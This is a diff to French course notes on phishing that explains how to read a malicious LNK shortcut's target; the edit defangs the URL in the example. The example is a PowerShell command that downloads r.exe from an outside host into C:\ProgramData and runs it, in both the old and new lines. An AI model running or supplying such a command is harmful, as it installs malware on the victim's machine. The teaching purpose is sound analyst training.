@@ -27,7 +27,7 @@ Le phishing passe le pare-feu : c'est l'utilisateur qui lance le malware. La pi�
 Lire la cible d'un raccourci sans l'ouvrir : clic droit › Propriétés › onglet Raccourci. Exemple de cible :
 
 ```powershell title="cible d'un LNK : télécharger le malware, puis le lancer"
-powershell.exe -c (New-object System.Net.WebClient).DownloadFile('https://breacheddomain.thm/FILTERED/r.exe','C:\\ProgramData\\r.exe'); start C:\\ProgramData\\r.exe
+powershell.exe -c (New-object System.Net.WebClient).DownloadFile('hxxps[://]breacheddomain[.]thm/FILTERED/r.exe','C:\\ProgramData\\r.exe'); start C:\\ProgramData\\r.exe
 ```
 
 ## Ce qu'on observe
